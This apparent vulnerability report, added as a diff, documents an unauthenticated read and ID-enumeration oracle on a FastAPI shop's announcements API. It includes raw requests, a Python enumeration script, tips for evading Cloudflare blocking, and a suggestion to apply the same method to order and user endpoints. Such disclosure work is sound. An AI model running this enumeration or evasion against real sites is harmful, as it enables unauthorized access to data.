@@ -1,0 +1,61 @@
+# /api/v1/announcements/{id} 未鉴权对象级读取 + 存在性预言机枚举（FastAPI 自研商城）
+
+## 前置条件
+- 目标为 FastAPI 系 JSON API（响应封装 success/data/message/code，404 走 {"detail": ...}），公告模块挂在 /api/v1/announcements。
+- 全程匿名，无需 token / cookie / 验证码。
+- 本类域若 curl 被 Cloudflare TLS 指纹间歇重置，改用 python requests 会话（verify=False 亦可），间隔 ≥0.3s。
+
+## 复现步骤
+
+### ① 匿名读对象全字段（POC 主体）
+GET /api/v1/announcements/1 HTTP/1.1
+Host: <TARGET>
+Accept: application/json
+
+判据：HTTP 200，返回公告全字段 JSON：
+{"title":"...","content":"...","start_time":...,"end_time":...,"id":1,"created_by":1,"created_at":"...","updated_at":"..."}
+其中 created_by 为内部用户 id（管理员=1），属对象级数据被零凭据读取。
+
+### ② 存在性预言机（枚举有效 id）
+GET /api/v1/announcements/<id>
+- 200 + 全字段 JSON ⇒ 有效 id
+- 404 {"detail":"公告不存在或已禁用"} ⇒ 无效或已禁用 id
+200/404 稳定可区分 ⇒ 构成存在性预言机，可安全做整数枚举。
+
+### ③ 确认主键类型（int）
+GET /api/v1/announcements/abc HTTP/1.1
+Host: <TARGET>
+
+判据：HTTP 422
+{"success":false,"data":null,"message":"Validation error: path.announcement_id: Input should be a valid integer, unable to parse string as an integer","code":422}
+⇒ id 为 int 主键，可做纯整数顺序枚举，无需字典。
+
+### ④ 越权边界确认（如实记录）
+GET /api/v1/announcements/4 HTTP/1.1
+Host: <TARGET>
+Authorization: Bearer <普通用户JWT>
+
+判据：200，响应体与匿名请求逐字节相同 ⇒ 不存在「登录后才可见」的额外公告，越权面仅限公开数据。
+
+## 批量枚举示例（python requests，限速 0.3s）
+import requests, time
+s = requests.Session(); s.verify = False
+for i in range(1, 301):
+    r = s.get(f"https://<TARGET>/api/v1/announcements/{i}", timeout=10,
+              headers={"Accept": "application/json"})
+    if r.status_code == 200:
+        print(i, r.json().get("title"))
+    time.sleep(0.3)
+
+实测（匿名）：枚举 1–300 仅 1/2/4 返回 200，与公开列表 /api/v1/announcements 返回的 IDS [4,2,1] 完全一致。
+
+## 失败时的常见原因
+- 全部 404 但列表有数据：路径前缀/版本不同（/api/v1 vs /api），先 GET /api/v1/announcements 列表拿真实 id 再回放详情。
+- 连接被重置：Cloudflare 类 TLS 指纹拦截 curl，换 python requests 会话或调 UA。
+- 422 报文无自定义封装：目标封装与本次（success/data/message/code）不同，判据按实际响应改。
+- 枚举无差异（统一 200 空对象或统一 404/403）：无存在性预言机，别硬枚举，退回列表端点取 id。
+
+## 边界与定级（low）
+- 内容与列表端点同源，未发现禁用/定时公告越权泄漏；带登录态无增量。
+- created_by=1 泄露内部管理员用户 id，但未发现解析该 id 的未鉴权端点，暂无升级路径。
+- 价值在于：同类 FastAPI /api/v1/{resource}/{id} 端点可套用同一套「详情直读 + 422 验主键 + 404/200 预言机」判定流，先打公开可读资源定位框架行为，再转打敏感资源（订单/用户）看是否同款无鉴权。
